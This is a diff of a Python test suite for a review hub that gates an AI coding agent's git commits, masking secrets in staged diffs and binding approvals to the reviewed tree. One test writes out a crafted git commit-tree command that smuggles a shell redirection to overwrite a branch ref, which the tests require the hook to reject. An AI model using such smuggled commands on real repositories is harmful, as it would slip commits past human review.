+            diffs.valid_diff([{**found["deploy.sh"], "status": "B", "patch": "", "additions": 0, "deletions": 0, "note": staged_diff.binary_note(1, "0" * 64, "M")}], NEVER)
+
+    def test_a_submodule_bump_ships_the_subproject_lines_git_diff_shows(self):
+        old, new = "1" * 40, "2" * 40
+        git(self.repo, "update-index", "--add", "--cacheinfo", f"160000,{old},sub")
+        git(self.repo, "commit", "-q", "-m", "submodule")
+        git(self.repo, "update-index", "--cacheinfo", f"160000,{new},sub")
+        diff = staged_diff.review_diff(self.repo, self.rules)[0]
+        found = next(entry for entry in diff if entry["path"] == "sub")
+        shown = git(self.repo, "diff", "--cached", "--", "sub").splitlines()
+        self.assertEqual((found["status"], found["mode"], found["note"]), ("M", "160000", hub_limits.GITLINK_NOTE))
+        self.assertEqual(found["patch"].split("\n"), shown[shown.index(next(line for line in shown if line.startswith("@@"))):])
+        self.assertEqual(staged_diff.unshown_paths(diff), [])
+        self.assertEqual(diffs.valid_diff(diff, NEVER), diff)
 
     def test_without_secret_rules_or_with_a_broken_rule_file_every_text_file_is_withheld_and_sealed(self):
         broken = self.root / "broken-rules"
@@ -489,7 +612,7 @@ class TestStagedDiff(unittest.TestCase):
         for rules in (None, self.root / "missing", broken):
             with self.subTest(rules=str(rules)):
                 found, sealed = staged_diff.review_diff(self.repo, rules)
-                self.assertEqual([(entry["patch"], entry["note"]) for entry in found], [("", WITHHELD)] * 3 + [("", "")])
+                self.assertEqual([(entry["patch"], entry["note"]) for entry in found], [("", WITHHELD)] * 3 + [("", logo_note(self.repo))])
                 self.assertEqual(sealed, {"added.txt": "@@ -0,0 +1 @@\n+fresh", "app.py": APP_CLEAR, "gone.txt": "@@ -1 +0,0 @@\n-bye"})
         self.assertIsNone(staged_diff.secret_rules(broken))
 
@@ -608,7 +731,7 @@ class TestStagedDiff(unittest.TestCase):
         edits = {
             "masked content": lambda: (self.repo / "app.py").write_text(f"{SECRET}\nslipped in\n", encoding="utf-8"),
             "mode only": lambda: (self.repo / "added.txt").chmod(0o755),
-            "binary": lambda: (self.repo / "logo.png").write_bytes(b"\x89PNG\x00\x03"),
+            "binary": lambda: (self.repo / "logo.png").write_bytes(b"\x89PNG\r\n\x1a\n\x00\x03"),
         }
         for case, edit in edits.items():
             with self.subTest(case=case):
@@ -617,7 +740,8 @@ class TestStagedDiff(unittest.TestCase):
                 index = subprocess.run(["git", "ls-files", "-s", "-z"], cwd=self.repo, capture_output=True, check=True).stdout
                 diff, sealed, files = staged_diff.bound_review(self.repo, hashlib.sha256(index).hexdigest(), self.rules)
                 self.assertEqual((diff, sealed), staged_diff.review_diff(self.repo, self.rules))
-                self.assertEqual((pinned, shown), (hashlib.sha256(index).hexdigest(), {"diff": diff, "sealed": sealed, "files": files}))
+                head = git(self.repo, "rev-parse", "HEAD").strip()
+                self.assertEqual((pinned["binding"], pinned["parent"], shown), (hashlib.sha256(index).hexdigest(), head, {"diff": diff, "sealed": sealed, "files": files, "parent": head, "branch": "main"}))
                 self.assertEqual(permission_hook.bound(ALLOW, ask, pinned), ALLOW)
                 edit()
                 self.assertEqual(permission_hook.bound(ALLOW, ask, pinned), ALLOW)
@@ -640,7 +764,7 @@ class TestStagedDiff(unittest.TestCase):
                 self.assertEqual(chosen["behavior"], "deny")
                 self.assertTrue(chosen["message"].startswith(f"{permission_hook.UNBOUND}: "), chosen)
                 self.assertNotIn("\x07", chosen["message"])
-        with mock.patch.object(staged_diff, "binding", side_effect=staged_diff.DiffError("unmerged")):
+        with mock.patch.object(staged_diff, "pinned_commit", side_effect=staged_diff.DiffError("unmerged")):
             self.assertEqual(permission_hook.commit_diff(ask, self.rules), (None, {}))
         self.assertEqual(permission_hook.bound(ALLOW, {**ASK, "command": "make deploy"}, None), ALLOW)
 
@@ -656,7 +780,7 @@ class TestStagedDiff(unittest.TestCase):
         empty = self.root / "empty-rules"
         empty.mkdir()
         (empty / "none.yaml").write_text("rules: []\n", encoding="utf-8")
-        self.assertEqual({(entry["patch"], entry["note"]) for entry in staged_diff.review_diff(self.repo,empty)[0]}, {("", WITHHELD), ("", "")})
+        self.assertEqual({(entry["patch"], entry["note"]) for entry in staged_diff.review_diff(self.repo,empty)[0]}, {("", WITHHELD), ("", logo_note(self.repo))})
 
     def test_a_file_name_that_is_no_utf8_ships_as_backslash_escapes(self):
         (self.repo / os.fsdecode(b"caf\xe9.txt")).write_text("x\n", encoding="utf-8")
@@ -829,132 +953,14 @@ class TestStagedDiff(unittest.TestCase):
         with self.assertRaises(staged_diff.DiffError):
             staged_diff.merge_preview(self.repo, "0" * 40, self.rules)
 
-    def test_a_commit_tree_ask_ships_its_tree_against_the_first_parent_and_its_allow_needs_no_binding(self):
+    def test_a_commit_tree_ask_is_never_approvable_and_never_turns_into_a_plain_allow(self):
         tree = git(self.repo, "write-tree").strip()
         head = git(self.repo, "rev-parse", "HEAD").strip()
         ask = {**ASK, "tool": "Bash", "command": f"git commit-tree {tree} -p {head} -m 'fix commit'", "cwd": str(self.repo)}
-        diff, sealed, files = staged_diff.tree_review(self.repo, tree, self.rules)
-        self.assertEqual(permission_hook.commit_diff(ask, self.rules), (None, {"diff": diff, "sealed": sealed, "files": files}))
-        self.assertFalse(permission_hook.unapprovable(ask))
-        self.assertEqual(permission_hook.bound(ALLOW, ask, None), ALLOW)
-        root = permission_hook.commit_diff({**ask, "command": f"git commit-tree {tree} -m root"}, self.rules)[1]["diff"]
-        self.assertEqual([(entry["path"], entry["status"]) for entry in root], [("added.txt", "A"), ("app.py", "A"), ("logo.png", "B")])
-        for command in (f"git commit-tree {head} -p {tree} -m x", f"git commit-tree {'0' * 40} -m x"):
+        for command in (ask["command"], f"git commit-tree {tree} -m root", f"git commit-tree -p {head} -m >.git/refs/heads/main --no-gpg-sign {tree}"):
             with self.subTest(command=command):
-                self.assertEqual(permission_hook.commit_diff({**ask, "command": command}, self.rules), (None, {}))
-
-
-class TestHubOperatorTasks(HubCase):
-    def scratch(self) -> tuple[Path, Path, dict]:
-        root = self.outside / "w1"
-        root.mkdir()
-        home = root / "home"
-        home.mkdir()
-        claude = {"HOME": str(home), "CLAUDE_CONFIG_DIR": str(home / ".claude"), "CLAUDE_PROJECT_DIR": str(root)}
-        return scratch_repo(root), rules_dir(root), {**os.environ, **GIT_ENV, **claude, "XDG_CACHE_HOME": str(home / ".cache")}
-
-    def test_approval_request_ships_the_masked_staged_diff_with_the_review_and_the_card_reads_it(self):
-        repo, rules, env = self.scratch()
-        notes = self.outside / "table.txt"
-        notes.write_text("🎯 95 💥 3", encoding="utf-8")
-        page = self.page("w1.html", PAGE)
-        command = [sys.executable, str(APPROVAL), "request", "--port", str(self.port), "--title", "feat: w1", "--page", page, "--notes", str(notes), "--gate", "pass", "--score", "🎯 95 💥 3", "--agent", "Skills", "--rules", str(rules)]
-        done = subprocess.run(command, cwd=repo, env=env, capture_output=True, text=True, timeout=60, check=False)
-        self.assertEqual(done.returncode, 0, done.stderr)
-        answer = json.loads(done.stdout)
-        self.assertEqual((answer["status"], answer["url"]), ("pending", f"{self.origin}/"))
-        item = next(item for item in self.snapshot()["inbox"] if item["id"] == answer["id"])
-        self.assertEqual((item["kind"], item["diff"], item["agent"], item["to"]), ("review", 4, "Skills", "Skills"))
-        status, _, body = self.get(f"/api/diffs/review/{answer['id']}")
-        self.assertEqual(status, 200, body)
-        shipped = json.loads(body)["diff"]
-        self.assertEqual([(entry["path"], entry["status"], entry["note"]) for entry in shipped], [("added.txt", "A", ""), ("app.py", "M", MASKED), ("gone.txt", "D", ""), ("logo.png", "B", "")])
-        self.assertEqual(shipped[1]["patch"], APP_SHOWN)
-        self.assertNotIn(b"plain-example", body)
-        self.assertNotIn("plain-example", json.dumps(self.snapshot()))
-        sealed = self.state / "pages" / f"{answer['id']}.review-sealed.json"
-        self.assertEqual(sealed.stat().st_mode & 0o777, 0o600)
-        status, _, body = self.reveal("review", answer["id"], ["app.py"], self.reveal_proof("review", answer["id"], ["app.py"], self.pin()))
-        self.assertEqual((status, json.loads(body)["patches"]), (200, {"app.py": APP_CLEAR}), body)
-        self.assertEqual(self.tool("review_status", {"id": answer["id"]})["structuredContent"]["tree"], git(repo, "write-tree").strip())
-        for path in ("/api/diffs/review/0123456789abcdef", f"/api/diffs/ask/{answer['id']}", f"/api/diffs/decision/{answer['id']}"):
-            with self.subTest(path=path):
-                self.assertEqual(self.get(path)[0], 404)
-
-    def test_a_review_request_takes_a_diff_past_the_old_body_limit_and_refuses_a_broken_one(self):
-        big = [{"path": f"f{index}.txt", "status": "A", "mode": "100644", "additions": 1, "deletions": 0, "patch": "@@ -0,0 +1 @@\n+" + "x" * 300_000, "note": ""} for index in range(5)]
-        arguments = {**self.arguments("feat: big", "", self.page("big.html", PAGE)), "agent": "Skills", "diff": big}
-        result = self.tool("review_request", arguments)
-        self.assertFalse(result["isError"], result)
-        self.assertEqual(len(json.loads(self.get(f"/api/diffs/review/{result['structuredContent']['id']}")[2])["diff"]), 5)
-        good = {"path": "a", "status": "M", "mode": "100644 => 100755", "additions": 1, "deletions": 0, "patch": "@@ -1 +1 @@\n+x", "note": ""}
-        hidden = [good, {**good, "path": "b", "patch": "", "note": WITHHELD}, {**good, "path": "c", "note": MASKED}]
-        self.assertFalse(self.tool("review_request", {**arguments, "diff": hidden, "sealed": {"b": "@@ -1 +1 @@\n+y", "c": "@@ -1 +1 @@\n+z"}})["isError"])
-        for sealed in ({"a": "x"}, {"b": 1}, ["b"], {"b": "x" * (hub_limits.SEALED_LIMIT + 1)}):
-            with self.subTest(sealed=str(sealed)[:60]):
-                self.assertTrue(self.tool("review_request", {**arguments, "diff": hidden, "sealed": sealed})["isError"])
-        self.assertTrue(self.tool("review_request", {**{key: value for key, value in arguments.items() if key != "diff"}, "sealed": {"b": "x"}})["isError"])
-        for broken in ([{**good, "status": "X"}], [{**good, "status": "B"}], [{**good, "mode": "755"}], [{**good, "note": "hidden"}], [{**good, "note": WITHHELD}], [{**good, "masked": []}],
-                       [{**good, "extra": 1}], [{**good, "additions": -1}], {"a": 1}, [{**good, "path": "p" * (hub_limits.PATH_LIMIT + 1)}], [good] * (hub_limits.FILE_CAP + 1),
-                       [{**good, "patch": "x" * (diffs.DIFF_LIMIT + 1)}]):
-            with self.subTest(broken=str(broken)[:60]):
-                self.assertTrue(self.tool("review_request", {**arguments, "diff": broken})["isError"])
-
-    def test_approval_request_refuses_notes_past_the_hub_limit_instead_of_cutting_them(self):
-        repo, rules, env = self.scratch()
-        notes = self.outside / "long.txt"
-        notes.write_text("x" * (hub_limits.NOTES_LIMIT + 1), encoding="utf-8")
-        command = [sys.executable, str(APPROVAL), "request", "--port", str(self.port), "--title", "feat: w1", "--page", self.page("long.html", PAGE), "--notes", str(notes), "--gate", "pass", "--score", "🎯 95 💥 3", "--agent", "Skills", "--rules", str(rules)]
-        done = subprocess.run(command, cwd=repo, env=env, capture_output=True, text=True, timeout=60, check=False)
-        self.assertEqual((done.returncode, done.stdout), (1, ""))
-        self.assertIn(f"at most {hub_limits.NOTES_LIMIT}", done.stderr)
-
-    def test_the_hook_attaches_the_staged_diff_to_a_git_commit_ask_and_nothing_to_other_commands(self):
-        repo, rules, env = self.scratch()
-        with mock.patch.object(staged_diff, "CACHE", self.outside / "cache.json"), mock.patch.dict(os.environ, {key: env[key] for key in ("HOME", "CLAUDE_CONFIG_DIR", "CLAUDE_PROJECT_DIR")}):
-            commit = {**ASK, "command": "git commit -m 'feat: w1'", "cwd": str(repo)}
-            pinned, attached = permission_hook.commit_diff(commit, rules)
-            index = subprocess.run(["git", "ls-files", "-s", "-z"], cwd=repo, capture_output=True, check=True).stdout
-            self.assertEqual(([entry["path"] for entry in attached["diff"]], pinned), (["added.txt", "app.py", "gone.txt", "logo.png"], hashlib.sha256(index).hexdigest()))
-            self.assertEqual(permission_hook.commit_diff({**commit, "command": "make deploy"}, rules), (None, {}))
-            self.assertEqual(permission_hook.commit_diff({**commit, "tool": "Write"}, rules), (None, {}))
-            self.assertEqual(permission_hook.commit_diff({**commit, "cwd": str(self.outside / "nowhere")}, rules), (None, {}))
-            ask = {key: commit[key] for key in ("tool", "command", "cwd", "session", "agent")}
-            ask_id = permission_hook.create(f"http://{self.host}", ask, 60, permission_hook.commit_diff(ask, rules)[1], "", False, "")
-        item = next(item for item in self.snapshot()["inbox"] if item["id"] == ask_id)
-        self.assertEqual((item["kind"], item["diff"]), ("ask", 4))
-        status, _, body = self.get(f"/api/diffs/ask/{ask_id}")
-        self.assertEqual((status, [entry["status"] for entry in json.loads(body)["diff"]]), (200, ["A", "M", "D", "B"]))
-        self.assertEqual((attached["sealed"], json.loads(body)["diff"][1]["patch"]), ({"app.py": APP_CLEAR}, APP_SHOWN))
-        self.assertEqual((self.state / "pages" / f"{ask_id}.ask-sealed.json").stat().st_mode & 0o777, 0o600)
-        status, _, body = self.reveal("ask", ask_id, ["app.py"], self.reveal_proof("ask", ask_id, ["app.py"], self.pin()))
-        self.assertEqual((status, json.loads(body)["patches"]), (200, {"app.py": APP_CLEAR}), body)
-        plain = self.create_ask(ASK)
-        self.assertIsNone(next(item for item in self.snapshot()["inbox"] if item["id"] == plain)["diff"])
-        self.assertEqual(self.post_json("/api/asks", {**ASK, "diff": [{"path": "a"}]}, self.local())[0], 400)
-
-    def test_an_ask_whose_encoded_body_passes_the_hub_limit_goes_without_its_diff_instead_of_a_413(self):
-        wide = "\U0001f600" * (hub_limits.DIFF_LIMIT // 4 - 16)
-        diff = [{"path": "wide.txt", "status": "A", "mode": "100644", "additions": 1, "deletions": 0, "patch": f"@@ -0,0 +1 @@\n+{wide}", "note": ""}]
-        self.assertEqual(diffs.valid_diff(diff), diff)
-        ask = {key: ASK[key] for key in ("tool", "command", "cwd", "session", "agent")}
-        self.assertGreater(len(permission_hook.encoded({**ask, "timeout": 60, "diff": diff})), hub_limits.DIFF_BODY_LIMIT)
-        ask_id = permission_hook.create(f"http://{self.host}", ask, 60, {"diff": diff}, "", False, "")
-        self.assertIsNone(next(item for item in self.snapshot()["inbox"] if item["id"] == ask_id)["diff"])
-        small = permission_hook.create(f"http://{self.host}", ask, 60, {"diff": [{**diff[0], "patch": "@@ -0,0 +1 @@\n+\U0001f600"}]}, "", False, "")
-        self.assertEqual(next(item for item in self.snapshot()["inbox"] if item["id"] == small)["diff"], 1)
-
-    def test_approval_request_with_a_broken_rule_file_withholds_every_text_file_and_exits_0(self):
-        repo, rules, env = self.scratch()
-        (rules / "secrets" / "test.yaml").write_text("cwe: CWE-798\nrules: [unclosed\n", encoding="utf-8")
-        notes = self.outside / "broken.txt"
-        notes.write_text("notes", encoding="utf-8")
-        command = [sys.executable, str(APPROVAL), "request", "--port", str(self.port), "--title", "feat: w1", "--page", self.page("broken.html", PAGE), "--notes", str(notes), "--gate", "pass", "--score", "🎯 95 💥 3", "--agent", "Skills", "--rules", str(rules)]
-        done = subprocess.run(command, cwd=repo, env=env, capture_output=True, text=True, timeout=60, check=False)
-        self.assertEqual(done.returncode, 0, done.stderr)
-        self.assertNotIn("Traceback", done.stderr)
-        shipped = json.loads(self.get(f"/api/diffs/review/{json.loads(done.stdout)['id']}")[2])["diff"]
-        self.assertEqual([(entry["patch"], entry["note"]) for entry in shipped], [("", WITHHELD)] * 3 + [("", "")])
+                shaped = {**ask, "command": command}
+                self.assertEqual((permission_hook.commit_diff(shaped, self.rules), permission_hook.unapprovable(shaped), permission_hook.bound(ALLOW, shaped, None)), ((None, {}), True, None))
 
 
 class TestSharedLimits(unittest.TestCase):
@@ -962,7 +968,7 @@ class TestSharedLimits(unittest.TestCase):
         self.assertEqual(Path(signed.limits.__file__).resolve(), (HUB / "client" / "hub_limits.py").resolve())
         self.assertEqual((staged_diff.DIFF_LIMIT, diffs.DIFF_LIMIT, reviewing.NOTES_LIMIT), (hub_limits.DIFF_LIMIT, hub_limits.DIFF_LIMIT, hub_limits.NOTES_LIMIT))
         self.assertEqual((diffs.DIFF_BODY_LIMIT, diffs.FILE_CAP, diffs.PATH_LIMIT, fields.PATH_LIMIT, permission_hook.PATH_LIMIT), (hub_limits.DIFF_BODY_LIMIT, hub_limits.FILE_CAP, *[hub_limits.PATH_LIMIT] * 3))
-        self.assertEqual((staged_diff.WITHHELD, staged_diff.MASKED, staged_diff.MASK, diffs.NOTES), (WITHHELD, MASKED, MASK, ("", WITHHELD, MASKED)))
+        self.assertEqual((staged_diff.WITHHELD, staged_diff.MASKED, staged_diff.MASK, staged_diff.UNSHOWN, diffs.NOTES), (WITHHELD, MASKED, MASK, hub_limits.UNSHOWN, ("", WITHHELD, MASKED, *hub_limits.UNSHOWN, hub_limits.GITLINK_NOTE)))
         self.assertEqual((staged_diff.SEALED_LIMIT, diffs.SEALED_LIMIT), (hub_limits.SEALED_LIMIT, hub_limits.SEALED_LIMIT))
         self.assertTrue(fields.PATH.fullmatch("/" + "p" * (hub_limits.PATH_LIMIT - 1)))
         self.assertFalse(fields.PATH.fullmatch("/" + "p" * hub_limits.PATH_LIMIT))
